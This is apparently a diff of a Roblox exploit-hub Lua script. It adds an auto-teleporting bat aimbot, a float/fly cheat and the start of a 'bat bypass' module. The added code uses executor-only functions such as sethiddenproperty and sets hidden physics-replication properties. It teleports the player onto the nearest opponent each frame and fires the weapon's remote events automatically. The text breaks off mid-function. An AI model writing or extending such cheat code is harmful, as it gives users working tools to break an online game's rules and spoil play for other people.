+    progressPct.ZIndex = 54
+    progressPct.Parent = track
+
+    -- FPS / MS a la derecha (Rival los usa; no afecta el diseño principal)
+    local statsCol = Instance.new("Frame")
+    statsCol.Name = "StatsColumn"
+    statsCol.Size = UDim2.fromOffset(54, 28)
+    statsCol.Position = UDim2.new(1, -60, 0.5, -14)
+    statsCol.BackgroundTransparency = 1
+    statsCol.ZIndex = 55
+    statsCol.Parent = pbFrame
+
+    local statsDivider = Instance.new("Frame")
+    statsDivider.Name = "StatsDivider"
+    statsDivider.Size = UDim2.fromOffset(1, 30)
+    statsDivider.Position = UDim2.new(1, -66, 0.5, -15)
+    statsDivider.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    statsDivider.BorderSizePixel = 0
+    statsDivider.ZIndex = 56
+    statsDivider.Parent = pbFrame
+
+    local fpsLbl = Instance.new("TextLabel")
+    fpsLbl.Name = "FPSNeon"
+    fpsLbl.Size = UDim2.new(1, 0, 0, 13)
+    fpsLbl.Position = UDim2.fromOffset(0, 0)
+    fpsLbl.BackgroundTransparency = 1
+    fpsLbl.Text = "-- FPS"
+    fpsLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+    fpsLbl.Font = Enum.Font.GothamBold
+    fpsLbl.TextSize = 9
+    fpsLbl.TextXAlignment = Enum.TextXAlignment.Right
+    fpsLbl.TextStrokeTransparency = 1
+    fpsLbl.ZIndex = 56
+    fpsLbl.Parent = statsCol
+
+    local pingLbl = Instance.new("TextLabel")
+    pingLbl.Name = "PingNeon"
+    pingLbl.Size = UDim2.new(1, 0, 0, 13)
+    pingLbl.Position = UDim2.fromOffset(0, 13)
+    pingLbl.BackgroundTransparency = 1
+    pingLbl.Text = "-- MS"
+    pingLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+    pingLbl.Font = Enum.Font.GothamBold
+    pingLbl.TextSize = 9
+    pingLbl.TextXAlignment = Enum.TextXAlignment.Right
+    pingLbl.TextStrokeTransparency = 1
+    pingLbl.ZIndex = 56
+    pingLbl.Parent = statsCol
+
+    stealHud.stats = fpsLbl
+    stealHud.pingLabel = pingLbl
+    stealHud.fpsLabel = fpsLbl
+    updateStealProgress(stealHud.value, stealHud.state)
     drag(pbFrame)
+    MVPUI.fit()
+    do
+        local viewConnection
+        local function followCamera()
+            if viewConnection then viewConnection:Disconnect() end
+            local cam = Workspace.CurrentCamera
+            if cam then viewConnection = cam:GetPropertyChangedSignal("ViewportSize"):Connect(MVPUI.fit) end
+            MVPUI.fit()
+        end
+        local cameraConnection = Workspace:GetPropertyChangedSignal("CurrentCamera"):Connect(followCamera)
+        followCamera()
+        gui.Destroying:Connect(function()
+            cameraConnection:Disconnect()
+            if viewConnection then viewConnection:Disconnect() end
+        end)
+    end
+    MVPUI.effectsLoop(gui)
+    task.spawn(function() pcall(function() game:GetService("ContentProvider"):PreloadAsync({bg}) end) end)
+
+    -- Keep MVP's original category navigation inside Or's compact shell.
+    tabBar.Visible = true
+    tabContent.Position = UDim2.fromOffset(62, 34)
+    tabContent.Size = UDim2.new(1, -62, 1, -34)
 end
 
-function createMobilePanel()
-    local panel = Instance.new("ScreenGui")
-    panel.Name = "ORSMobilePanel"
-    panel.ResetOnSpawn = false
-    panel.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
-    panel.DisplayOrder = 1000
-    local okPanel = pcall(function() panel.Parent = game:GetService("CoreGui") end)
-    if not okPanel then panel.Parent = LP:WaitForChild("PlayerGui") end
-
-    local BTN_W, BTN_H = 54, 46
-    local buttons = {}
-    local buttonNames = {"DropBR", "AutoLeft", "AutoBat", "AutoRight", "TpDown", "Carry", "Lagger1", "Lagger2", "InstaReset"}
-    local buttonTexts = {"DROP\nBR", "AUTO\nLEFT", "BAT\nAIMBOT", "AUTO\nRIGHT", "TP\nDOWN", "CARRY\nSPD", "LAGGER\nNORMAL", "LAGGER\nCARRY", "INSTA\nRESET"}
-
-    local function createButton(name, text, isToggle, callback)
-        local btn = Instance.new("TextButton", panel)
-        btn.Name = name
-        btn.Size = UDim2.new(0, BTN_W, 0, BTN_H)
-        btn.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
-        btn.BorderSizePixel = 0
-        btn.Text = ""
-        btn.AutoButtonColor = false
-        btn.Active = true
-        btn.Selectable = true
-        btn.ClipsDescendants = true
-        btn.ZIndex = 10
-
-        local savedPos = savedButtonPositions[name]
-        if savedPos then
-            btn.Position = UDim2.new(savedPos.XScale or 0, savedPos.X or 0, savedPos.YScale or 0, savedPos.Y or 0)
-        else
-            local defX, defY = getDefaultButtonPosition(name)
-            btn.Position = UDim2.new(0, defX, 0, defY)
-        end
-
-        btn.BackgroundColor3 = Color3.fromRGB(12, 12, 12)
-        Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 12)
-
-        local bgGrad = Instance.new("UIGradient", btn)
-        bgGrad.Name = "BtnGrad"
-        bgGrad.Rotation = 135
-        bgGrad.Color = ColorSequence.new({
-            ColorSequenceKeypoint.new(0.00, Color3.fromRGB(35, 35, 35)),
-            ColorSequenceKeypoint.new(0.55, Color3.fromRGB(18, 18, 18)),
-            ColorSequenceKeypoint.new(1.00, Color3.fromRGB(8, 8, 8)),
-        })
-
-        local stroke = Instance.new("UIStroke", btn)
-        stroke.Color = Color3.fromRGB(90, 90, 90)
-        stroke.Thickness = 1.2
-        stroke.Transparency = 0.25
-        stroke.Name = "NormalStroke"
-
-        local glow = Instance.new("Frame", btn)
-        glow.Name = "ActiveGlow"
-        glow.Size = UDim2.new(1, 0, 0, 3)
-        glow.Position = UDim2.new(0, 0, 1, -3)
-        glow.BackgroundColor3 = Color3.fromRGB(220, 220, 220)
-        glow.BackgroundTransparency = 1
-        glow.BorderSizePixel = 0
-        glow.ZIndex = 11
-        glow.Visible = false
-        Instance.new("UICorner", glow).CornerRadius = UDim.new(1, 0)
-
-        local artwork = Instance.new("ImageLabel", btn)
-        artwork.Name = "ORSButtonArtwork"
-        artwork.Size = UDim2.fromScale(1, 1)
-        artwork.Position = UDim2.fromScale(0, 0)
-        artwork.BackgroundTransparency = 1
-        artwork.ImageTransparency = 0.42
-        artwork.ScaleType = Enum.ScaleType.Crop
-        artwork.Visible = false
-        artwork.ZIndex = 11
-        Instance.new("UICorner", artwork).CornerRadius = UDim.new(0, 12)
-
-        local label = Instance.new("TextLabel", btn)
-        label.Name = "TextLabel"
-        label.Size = UDim2.new(1, -4, 1, -4)
-        label.Position = UDim2.new(0, 2, 0, 2)
-        label.BackgroundTransparency = 1
-        label.Text = text
-        label.TextColor3 = Color3.fromRGB(235, 235, 235)
-        label.Font = Enum.Font.GothamBlack
-        label.TextSize = 11
-        label.TextWrapped = true
-        label.ZIndex = 12
-
-        local buttonCorner = btn:FindFirstChildOfClass("UICorner")
-        if buttonCorner then
-            local radius = orsButtonType == "Square" and 3 or (orsButtonType == "Circle" and 23 or 12)
-            buttonCorner.CornerRadius = UDim.new(0, radius)
-        end
-        local buttonArtwork = btn:FindFirstChild("ORSButtonArtwork")
-        if buttonArtwork then
-            buttonArtwork.Image = orsGetBackgroundAsset() or ""
-            buttonArtwork.Visible = orsBackgroundButtons and orsGetBackgroundAsset() ~= nil
-        end
-
-        local uiScale = Instance.new("UIScale", btn)
-        uiScale.Scale = floatingButtonScale
-        table.insert(_floatingUIScales, uiScale)
-
-        local active = false
-        local function setActive(state)
-            active = state
-            btn:SetAttribute("MobActive", state and true or false)
-            paintFloatingBtn(btn, state)
-        end
-        setActive(false)
-
-        local dragging, hasMoved, dragStart, startPos, activeInput = false, false, nil, nil, nil
-        local movedDistance, suppressActivationUntil = 0, -1
-        local mover = newSmoothMover(btn)
-
-        local function onInputBegan(input)
-            local inputType = input.UserInputType
-            if inputType == Enum.UserInputType.MouseButton1 or inputType == Enum.UserInputType.Touch then
-                dragging = true
-                hasMoved = false
-                movedDistance = 0
-                activeInput = input
-                dragStart = input.Position
-                startPos = btn.Position
-                _isDraggingButton = true
-            end
-        end
-
-        local function onInputChanged(input)
-            if not dragging or not activeInput then return end
-            local isMouseMove = activeInput.UserInputType == Enum.UserInputType.MouseButton1
-                and input.UserInputType == Enum.UserInputType.MouseMovement
-            local isTouchMove = activeInput.UserInputType == Enum.UserInputType.Touch and input == activeInput
-            if not isMouseMove and not isTouchMove then return end
-            local delta = input.Position - dragStart
-            movedDistance = delta.Magnitude
-            if movedDistance >= 12 then
-                hasMoved = true
-                suppressActivationUntil = os.clock() + 0.25
-                if not uiLocked then
-                    mover.move(0, startPos.X.Offset + delta.X, 0, startPos.Y.Offset + delta.Y)
+do
+    
+    local function findGlobalFunc(...)
+        local sources = {}
+        pcall(function() if getgenv then table.insert(sources, getgenv()) end end)
+        pcall(function() table.insert(sources, _G) end)
+        pcall(function() if getfenv then table.insert(sources, getfenv()) end end)
+        for i = 1, select("#", ...) do
+            local name = select(i, ...)
+            for _, env in ipairs(sources) do
+                if type(env) == "table" then
+                    local ok, val = pcall(function() return env[name] end)
+                    if ok and type(val) == "function" then return val end
                 end
             end
         end
+        return nil
+    end
 
-        local function finishInput(input)
-            if not dragging or not activeInput then return end
-            local isMouseEnd = activeInput.UserInputType == Enum.UserInputType.MouseButton1
-                and input.UserInputType == Enum.UserInputType.MouseButton1
-            local isTouchEnd = activeInput.UserInputType == Enum.UserInputType.Touch and input == activeInput
-            if not isMouseEnd and not isTouchEnd then return end
-            mover.stop()
-            if movedDistance >= 12 and not uiLocked and hasMoved then
-                savedButtonPositions[name] = {
-                    X = btn.Position.X.Offset, Y = btn.Position.Y.Offset,
-                    XScale = btn.Position.X.Scale, YScale = btn.Position.Y.Scale,
-                }
-                task.defer(function()
-                    pcall(function() saveAllSettings(true) end)
-                end)
+    local setHiddenProp = findGlobalFunc(
+        "sethiddenproperty", "set_hidden_property",
+        "sethiddenprop", "set_hidden_prop"
+    )
+    local function setHidden(instance, prop, value)
+        if not instance then return false end
+        if setHiddenProp then
+            local ok = pcall(setHiddenProp, instance, prop, value)
+            if ok then return true end
+        end
+        return false
+    end
+
+    local TP = {
+        enabled   = false,
+        conn      = nil,
+        char      = nil,
+        h         = nil,
+        hrp       = nil,
+        cooldown  = false,
+        
+        batSpeed     = 40,   
+        currentVersion = "V1", 
+        silentAim    = false,
+    }
+
+    local function isBatTool(tool)
+        if not tool or not tool:IsA("Tool") then return false end
+        local n = string.lower(tool.Name)
+        return n:find("bat", 1, true) ~= nil or n:find("slap", 1, true) ~= nil
+    end
+
+    local function getBat()
+        local c = LP.Character or TP.char
+        if not c then return nil end
+        local hum = c:FindFirstChildOfClass("Humanoid")
+        for _, ch in ipairs(c:GetChildren()) do
+            if isBatTool(ch) then return ch end
+        end
+        local bp = LP:FindFirstChildOfClass("Backpack") or LP:FindFirstChild("Backpack")
+        if bp then
+            for _, ch in ipairs(bp:GetChildren()) do
+                if isBatTool(ch) then
+                    if hum then
+                        pcall(function() hum:EquipTool(ch) end)
+                    else
+                        pcall(function() ch.Parent = c end)
+                    end
+                    return ch
+                end
             end
-            dragging = false
-            hasMoved = false
-            movedDistance = 0
-            dragStart = nil
-            startPos = nil
-            activeInput = nil
-            _isDraggingButton = false
+        end
+        return nil
+    end
+
+    local function getHitDelay()
+        local t = 0.12 - ((TP.batSpeed - 10) / 70) * 0.105
+        return math.clamp(t, 0.015, 0.12)
+    end
+
+    local function tryHit()
+        if TP.cooldown then return end
+        TP.cooldown = true
+        pcall(function()
+            local bat = getBat()
+            if not bat then return end
+            pcall(function() bat:Activate() end)
+            for _, d in ipairs(bat:GetDescendants()) do
+                if d:IsA("RemoteEvent") then pcall(function() d:FireServer() end) end
+            end
+            local ev = bat:FindFirstChildWhichIsA("RemoteEvent")
+            if ev then pcall(function() ev:FireServer() end) end
+        end)
+        task.delay(getHitDelay(), function() TP.cooldown = false end)
+    end
+
+    local function getClosest()
+        local myHrp = TP.hrp
+        if not myHrp or not myHrp.Parent then
+            local c = LP.Character
+            myHrp = c and c:FindFirstChild("HumanoidRootPart")
+            TP.hrp = myHrp
+        end
+        if not myHrp then return nil, math.huge end
+        local best, bestDist = nil, math.huge
+        for _, p in ipairs(Players:GetPlayers()) do
+            if p ~= LP and p.Character then
+                local hum = p.Character:FindFirstChildOfClass("Humanoid")
+                local tr  = p.Character:FindFirstChild("HumanoidRootPart")
+                if hum and hum.Health > 0 and tr and tr.Parent then
+                    local d = (myHrp.Position - tr.Position).Magnitude
+                    if d < bestDist then bestDist = d; best = p end
+                end
+            end
+        end
+        return best, bestDist
+    end
+
+    local function setupChar(newChar)
+        TP.char = newChar
+        task.wait(0.1)
+        TP.h   = newChar:WaitForChild("Humanoid", 5)
+        TP.hrp = newChar:WaitForChild("HumanoidRootPart", 5)
+    end
+
+    local function stopBatV2()
+        TP.enabled = false
+        if TP.conn then TP.conn:Disconnect(); TP.conn = nil end
+        TP.char = nil; TP.h = nil; TP.hrp = nil
+        TP.cooldown = false
+        if _unsuppressBodyLock then pcall(_unsuppressBodyLock, true) end
+    end
+
+    local function startBatV2()
+        if autoBatEnabled then disableAutoBat() end
+        stopBatV2()
+        TP.enabled = true
+        TP.char = LP.Character
+        if TP.char then
+            TP.h   = TP.char:FindFirstChildOfClass("Humanoid")
+            TP.hrp = TP.char:FindFirstChild("HumanoidRootPart")
+        end
+        if _suppressBodyLock then pcall(_suppressBodyLock) end
+
+        TP.conn = RunService.Heartbeat:Connect(function()
+            if not TP.enabled then return end
+            local c = LP.Character
+            if not c then return end
+            TP.char = c
+            TP.hrp  = c:FindFirstChild("HumanoidRootPart")
+            TP.h    = c:FindFirstChildOfClass("Humanoid")
+            if not TP.hrp or not TP.h or TP.h.Health <= 0 then return end
+
+            local target, dist = getClosest()
+            if not target or not target.Character then return end
+            local tr = target.Character:FindFirstChild("HumanoidRootPart")
+            if not tr then return end
+
+            setHidden(TP.hrp, "PhysicsRepRootPart", tr)
+
+            local targetPos = tr.Position + Vector3.new(0, 0.9, 0)
+            if dist > 4 then
+                TP.hrp.CFrame = CFrame.new(targetPos, tr.Position)
+            elseif dist > 1.5 then
+                TP.hrp.CFrame = CFrame.new(TP.hrp.Position:Lerp(targetPos, 0.55), tr.Position)
+            else
+                TP.hrp.CFrame = CFrame.new(targetPos, tr.Position)
+            end
+
+            pcall(function() TP.hrp.AssemblyAngularVelocity = Vector3.zero end)
+
+            local cam = workspace.CurrentCamera
+            if not TP.silentAim and cam then
+                cam.CFrame = CFrame.new(cam.CFrame.Position, tr.Position + Vector3.new(0, 0.5, 0))
+            end
+
+            if TP.currentVersion == "V1" then
+                tryHit()
+            end
+        end)
+    end
+
+    _G.__RivalHubStartBatV2 = startBatV2
+    _G.__RivalHubStopBatV2  = stopBatV2
+    _G.__RivalHubIsBatV2    = function() return TP.enabled == true end
+    _G.__RivalHubBatV2      = TP
+
+    LP.CharacterAdded:Connect(function(newChar)
+        task.wait(0.5)
+        setupChar(newChar)
+        if TP.enabled then
+            startBatV2()
+        end
+    end)
+    if LP.Character then task.spawn(function() setupChar(LP.Character) end) end
+end
+
+--  FLOAT (portado de Lust Hub)
+--=========================================================
+do
+    local old = rawget(_G, "__RivalHubFloat")
+    if type(old) == "table" then
+        local wasOn = old.running == true or old.conn ~= nil
+        old.running = false
+        old.cycleToken = (old.cycleToken or 0) + 1
+        if old.thread then pcall(task.cancel, old.thread); old.thread = nil end
+        if old.conn then pcall(function() old.conn:Disconnect() end); old.conn = nil end
+        if wasOn and type(old.groundTP) == "function" then pcall(old.groundTP) end
+    end
+end
+
+_G.__RivalHubFloat = {
+    RISE = 17, RATE = 55, CYCLE = 2.5, PAUSE = 0.5, SAMPLE = 0.08, PIT_MARGIN = 15,
+    conn = nil, thread = nil, running = false, locked = false,
+    targetY = nil, baseY = nil, baseGround = nil,
+    safeValid = false, safeX = 0, safeZ = 0, safeY = 0,
+    cycleToken = 0, _params = nil,
+}
+
+function _G.__RivalHubFloat.getHRP()
+    local c = LP.Character
+    if not c then return nil, nil end
+    return c:FindFirstChild("HumanoidRootPart"), c:FindFirstChildOfClass("Humanoid")
+end
+
+function _G.__RivalHubFloat.arm()
+    if _G.__CrystalAntiDieSource then pcall(_G.__CrystalAntiDieSource, "float", true) end
+end
+function _G.__RivalHubFloat.release()
+    if _G.__CrystalAntiDieSource then pcall(_G.__CrystalAntiDieSource, "float", false) end
+end
+
+function _G.__RivalHubFloat.findGround(char, hrp)
+    local FLOAT = _G.__RivalHubFloat
+    local params = FLOAT._params
+    if not params then
+        params = RaycastParams.new()
+        params.FilterType = Enum.RaycastFilterType.Exclude
+        params.IgnoreWater = true
+        pcall(function() params.RespectCanCollide = true end)
+        FLOAT._params = params
+    end
+    local filter = { char }
+    local plist = _GetPlayersCached()
+    for i = 1, #plist do
+        local plr = plist[i]
+        if plr ~= LP and plr.Character then filter[#filter + 1] = plr.Character end
+    end
+    local half = hrp.Size.Y * 0.5
+    if half <= 0 then half = 1 end
+    local origin = hrp.Position
+    local startY = origin.Y - half - 0.1
+    for _ = 1, 6 do
+        params.FilterDescendantsInstances = filter
+        local res = Workspace:Raycast(Vector3.new(origin.X, startY, origin.Z), Vector3.new(0, -1000, 0), params)
+        if not res then return nil, half end
+        local part = res.Instance
+        if part and part:IsA("BasePart") and part.CanCollide then
+            local model = part:FindFirstAncestorOfClass("Model")
+            if not (model and model:FindFirstChildOfClass("Humanoid")) then
+                return res.Position.Y, half
+            end
+        end
+        if part then filter[#filter + 1] = part end
+        startY = res.Position.Y - 0.05
+    end
+    return nil, half
+end
+
+function _G.__RivalHubFloat.isSafeGround(g)
+    local FLOAT = _G.__RivalHubFloat
+    if not g then return false end
+    if FLOAT.baseGround and g < FLOAT.baseGround - FLOAT.PIT_MARGIN then return false end
+    return true
+end
+
+function _G.__RivalHubFloat.groundTP()
+    local FLOAT = _G.__RivalHubFloat
+    local char = LP.Character
+    if not char then return end
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    if not hrp or not hum or hum.Health <= 0 then return end
+
+    local pos = hrp.Position
+    local x, z = pos.X, pos.Z
+    local groundY, half
+    pcall(function() groundY, half = FLOAT.findGround(char, hrp) end)
+
+    local relocated = false
+    if not FLOAT.isSafeGround(groundY) and FLOAT.safeValid then
+        x, z, groundY = FLOAT.safeX, FLOAT.safeZ, FLOAT.safeY
+        relocated = true
+    end
+
+    local targetY
+    if groundY then
+        half = half or math.max(hrp.Size.Y * 0.5, 1)
+        local off = half * 3
+        if hum.RigType ~= Enum.HumanoidRigType.R6 then
+            off = half + (hum.HipHeight or (half * 2))
+        end
+        if off ~= off or off < 1 or off > 12 then off = half * 3 end
+        targetY = groundY + off + 0.15
+    elseif FLOAT.baseY then
+        targetY = FLOAT.baseY
+    end
+
+    if targetY and targetY == targetY and targetY > -400 then
+        pcall(function()
+            if not relocated and pos.Y - targetY < 0.5 then
+                hrp.AssemblyLinearVelocity = Vector3.zero
+                return
+            end
+            hrp.CFrame = CFrame.new(x, targetY, z) * hrp.CFrame.Rotation
+            hrp.AssemblyLinearVelocity = Vector3.zero
+            hrp.AssemblyAngularVelocity = Vector3.zero
+        end)
+    end
+end
+
+function _G.__RivalHubFloat.startLoop()
+    local FLOAT = _G.__RivalHubFloat
+    if FLOAT.conn then return end
+    FLOAT.locked = false
+    FLOAT.targetY = nil
+
+    local char0 = LP.Character
+    local root0 = char0 and char0:FindFirstChild("HumanoidRootPart")
+    local hum0 = char0 and char0:FindFirstChildOfClass("Humanoid")
+    if hum0 then
+        pcall(function() hum0:ChangeState(Enum.HumanoidStateType.Freefall) end)
+    end
+
+    FLOAT.safeValid = false
+    FLOAT.baseGround = nil
+    if char0 and root0 then
+        local ok, g = pcall(FLOAT.findGround, char0, root0)
+        if ok and g then
+            FLOAT.baseGround = g
+            FLOAT.safeX, FLOAT.safeZ, FLOAT.safeY = root0.Position.X, root0.Position.Z, g
+            FLOAT.safeValid = true
+        end
+    end
+
+    local cChar, cRoot, cHum = nil, nil, nil
+    local sampleT = 0
+    FLOAT.conn = RunService.Heartbeat:Connect(function(dt)
+        local char = LP.Character
+        if char ~= cChar or not cRoot or not cRoot.Parent then
+            cChar = char
+            cRoot = char and char:FindFirstChild("HumanoidRootPart") or nil
+            cHum  = char and char:FindFirstChildOfClass("Humanoid") or nil
+        end
+        if not cRoot or not cHum or cHum.Health <= 0 then return end
+
+        local cf  = cRoot.CFrame
+        local pos = cf.Position
+        local vel = cRoot.AssemblyLinearVelocity
+
+        sampleT = sampleT + dt
+        if sampleT >= FLOAT.SAMPLE then
+            sampleT = 0
+            local ok, g = pcall(FLOAT.findGround, cChar, cRoot)
+            if ok and FLOAT.isSafeGround(g) then
+                FLOAT.safeX, FLOAT.safeZ, FLOAT.safeY = pos.X, pos.Z, g
+                FLOAT.safeValid = true
+            elseif ok and FLOAT.safeValid then
+                pos = Vector3.new(FLOAT.safeX, pos.Y, FLOAT.safeZ)
+                vel = Vector3.new(0, vel.Y, 0)
+            end
         end
 
-        hubConnect(btn.InputBegan, function(input)
-            onInputBegan(input)
-            if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-                TS:Create(uiScale, TweenInfo.new(0.08), {Scale = floatingButtonScale * 0.93}):Play()
-            end
-        end)
-        hubConnect(UIS.InputChanged, onInputChanged)
-        hubConnect(UIS.InputEnded, function(input)
-            finishInput(input)
-            if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-                TS:Create(uiScale, TweenInfo.new(0.12), {Scale = floatingButtonScale}):Play()
-            end
-        end)
-        hubConnect(btn.MouseEnter, function()
-            if active then return end
-            local hoverStroke = btn:FindFirstChildOfClass("UIStroke")
-            if hoverStroke then TS:Create(hoverStroke, TweenInfo.new(0.12), {Transparency = 0.1, Color = Color3.fromRGB(80, 80, 80)}):Play() end
-        end)
-        hubConnect(btn.MouseLeave, function()
-            if active then return end
-            local hoverStroke = btn:FindFirstChildOfClass("UIStroke")
-            if hoverStroke then TS:Create(hoverStroke, TweenInfo.new(0.15), {Transparency = 0.45, Color = Color3.fromRGB(160, 160, 160)}):Play() end
-        end)
-        hubConnect(btn.Activated, function()
-            if os.clock() < suppressActivationUntil then return end
-            if callback then
-                if isToggle then callback(setActive) else callback(setActive, active) end
-            end
-        end)
+        if not FLOAT.targetY then
+            FLOAT.baseY   = pos.Y
+            FLOAT.targetY = pos.Y + FLOAT.RISE
+        end
+        local y = FLOAT.targetY
+        if not FLOAT.locked then
+            y = math.min(pos.Y + FLOAT.RATE * dt, FLOAT.targetY)
+            if y >= FLOAT.targetY then FLOAT.locked = true end
+        end
+        cRoot.CFrame = CFrame.new(pos.X, y, pos.Z) * cf.Rotation
+        cRoot.AssemblyLinearVelocity = Vector3.new(vel.X, 0, vel.Z)
+    end)
+end
 
-        buttons[name] = {btn = btn, setActive = setActive, label = label}
+function _G.__RivalHubFloat.stopLoop(tpDown)
+    local FLOAT = _G.__RivalHubFloat
+    if FLOAT.conn then
+        pcall(function() FLOAT.conn:Disconnect() end)
+        FLOAT.conn = nil
+    end
+    if tpDown then pcall(FLOAT.groundTP) end
+end
+
+function _G.__RivalHubFloat.waitGrounded(timeout)
+    local FLOAT = _G.__RivalHubFloat
+    local deadline = os.clock() + (timeout or 3)
+    while os.clock() < deadline do
+        if not FLOAT.running then return end
+        local hrp, hum = FLOAT.getHRP()
+        if not hrp or not hum then return end
+        if hum.Health <= 0 then return end
+        if hum.FloorMaterial ~= Enum.Material.Air then
+            task.wait(FLOAT.PAUSE)
+            return
+        end
+        RunService.Heartbeat:Wait()
+    end
+end
+
+function _G.__RivalHubFloat.spawnCycle()
+    local FLOAT = _G.__RivalHubFloat
+    if FLOAT.thread then pcall(task.cancel, FLOAT.thread); FLOAT.thread = nil end
+    FLOAT.cycleToken = FLOAT.cycleToken + 1
+    local token = FLOAT.cycleToken
+    FLOAT.thread = task.spawn(function()
+        while FLOAT.running and FLOAT.cycleToken == token do
+            task.wait(FLOAT.CYCLE)
+            if not FLOAT.running or FLOAT.cycleToken ~= token then break end
+            FLOAT.stopLoop(true)
+            FLOAT.waitGrounded(3)
+            if not FLOAT.running or FLOAT.cycleToken ~= token then break end
+            FLOAT.startLoop()
+        end
+    end)
+end
+
+function _G.__RivalHubFloat.enable()
+    local FLOAT = _G.__RivalHubFloat
+    if FLOAT.running then return end
+    FLOAT.running = true
+    FLOAT.arm()
+    FLOAT.startLoop()
+    FLOAT.spawnCycle()
+end
+
+function _G.__RivalHubFloat.disable()
+    local FLOAT = _G.__RivalHubFloat
+    if not FLOAT.running then return end
+    FLOAT.running = false
+    FLOAT.cycleToken = FLOAT.cycleToken + 1
+    if FLOAT.thread then pcall(task.cancel, FLOAT.thread); FLOAT.thread = nil end
+    FLOAT.stopLoop(true)
+    FLOAT.safeValid = false
+    FLOAT.baseGround = nil
+    FLOAT.release()
+end
+
+function _G.__RivalHubFloatToggle()
+    local F = _G.__RivalHubFloat
+    if F.running then F.disable() else F.enable() end
+    if _G.__RivalHubFloatSetVisual then pcall(_G.__RivalHubFloatSetVisual, F.running) end
+    if mobSetFloat then pcall(mobSetFloat, F.running) end
+end
+
+function _G.__RivalHubFloatIsRunning()
+    return _G.__RivalHubFloat.running == true
+end
+
+
+-- ============================================================
+-- NINE DUELS | BAT BYPASS V2 (logic ported from supplied source)
+-- Isolated from the existing BAT BYPASS and TP BATE controls.
+-- ============================================================
+local ORBatBypassV2 = {
+    on = false, conn = nil, pingConn = nil, lastSwing = 0,
+    targetPlayer = nil, lastTargetPos = nil,
+    targetVelocity = Vector3.zero, smoothedVelocity = Vector3.zero,
+    velocityHistory = {}, accelerationHistory = {}, aerialVelocityHistory = {},
+    previousDirection = nil, lastDirectionChangeTime = 0,
+    airborneTime = 0, lastActivationTime = 0, currentPing = 0.1, realPingMs = 0,
+}
+local ORBatBypassV2CFG = {
+    FOLLOW_SPEED = 55, ACTIVATE_DISTANCE = 13, MIN_FOLLOW_DISTANCE = 1,
+    PREDICTION_TIME = 0.22, PREDICT_AHEAD = 3, MAX_VELOCITY_CHANGE = 150,
+    VELOCITY_SMOOTHING = 0.2, MAX_HORIZONTAL_VELOCITY = 80,
+    SERVER_TICKRATE = 1 / 60, MIN_PING_COMPENSATION = 0.03,
+    MAX_PING_COMPENSATION = 0.25, ACCELERATION_PREDICTION_WEIGHT = 0.3,
+    DIRECTION_CHANGE_DETECTION_TIME = 0.12, QUICK_DIRECTION_CHANGE_MULTIPLIER = 1.5,
+    GRAVITY = 196.2, AIR_CONTROL_FACTOR = 0.8, MIN_AIRBORNE_TIME = 0.08,
+}
+local function orBV2FindBat()
+    local char = LP.Character
+    if not char then return nil end
+    local equipped = char:FindFirstChildOfClass("Tool")
+    if equipped then
+        local n = equipped.Name:lower()
+        if n:find("bat", 1, true) or n:find("slap", 1, true) then return equipped end
+    end
+    for _, tool in ipairs(char:GetChildren()) do
+        if tool:IsA("Tool") and (tool.Name:lower():find("bat", 1, true) or tool.Name:lower():find("slap", 1, true)) then return tool end
+    end
+    local backpack = LP:FindFirstChildOfClass("Backpack")
+    if backpack then
+        for _, tool in ipairs(backpack:GetChildren()) do
+            if tool:IsA("Tool") and (tool.Name:lower():find("bat", 1, true) or tool.Name:lower():find("slap", 1, true)) then return tool end
+        end
+    end
+    return nil
+end
+local function orBV2Average(history)
+    if #history == 0 then return Vector3.zero end
+    local total = Vector3.zero
+    for _, value in ipairs(history) do total += value end
+    return total / #history
+end
+local function orBV2Push(history, value, maximum)
+    table.insert(history, value)
+    if #history > maximum then table.remove(history, 1) end
+end
+local function orBV2ResetTarget()
+    ORBatBypassV2.targetPlayer = nil
+    ORBatBypassV2.lastTargetPos = nil
+    ORBatBypassV2.targetVelocity = Vector3.zero
+    ORBatBypassV2.smoothedVelocity = Vector3.zero
+    ORBatBypassV2.velocityHistory = {}
+    ORBatBypassV2.accelerationHistory = {}
+    ORBatBypassV2.aerialVelocityHistory = {}
+    ORBatBypassV2.previousDirection = nil
+    ORBatBypassV2.airborneTime = 0
+end
+local function orBV2ClosestPlayer(root)
+    local closestDistance, closestPlayer = math.huge, nil
+    for _, player in ipairs(Players:GetPlayers()) do
+        if player ~= LP and player.Character then
+            local targetRoot = player.Character:FindFirstChild("HumanoidRootPart")
+            local targetHumanoid = player.Character:FindFirstChildOfClass("Humanoid")
+            if targetRoot and targetHumanoid and targetHumanoid.Health > 0 then
+                local distance = (root.Position - targetRoot.Position).Magnitude
+                if distance < closestDistance then
+                    closestDistance, closestPlayer = distance, player
+                end
+            end
+        end
+    end
+    return closestPlayer
+end
+local function orBV2Aim(root, direction)
+    if direction.Magnitude < 0.01 then return end
+    local crossVector = root.CFrame.LookVector:Cross(direction.Unit)
+    local angle = math.asin(math.clamp(crossVector.Magnitude, -1, 1))
+    root.AssemblyAngularVelocity = crossVector.Magnitude > 0.1 and crossVector.Unit * angle * 80 or Vector3.zero
+end
+local function orBV2UpdatePing()
+    local ok, value = pcall(function()
+        return game:GetService("Stats").Network.ServerStatsItem["Data Ping"]:GetValue()
+    end)
+    if ok and type(value) == "number" then ORBatBypassV2.realPingMs = math.floor(value) end
+    ORBatBypassV2.currentPing = math.clamp(ORBatBypassV2.realPingMs / 1000,
+        ORBatBypassV2CFG.MIN_PING_COMPENSATION, ORBatBypassV2CFG.MAX_PING_COMPENSATION)
+end
+local function stopORBatBypassV2()
+    ORBatBypassV2.on = false
+    if ORBatBypassV2.conn then pcall(function() ORBatBypassV2.conn:Disconnect() end); ORBatBypassV2.conn = nil end
+    ORBatBypassV2.pingConn = nil
+    local char = LP.Character
+    local hum = char and char:FindFirstChildOfClass("Humanoid")
+    local root = char and char:FindFirstChild("HumanoidRootPart")
+    if hum then pcall(function() hum.AutoRotate = true end) end
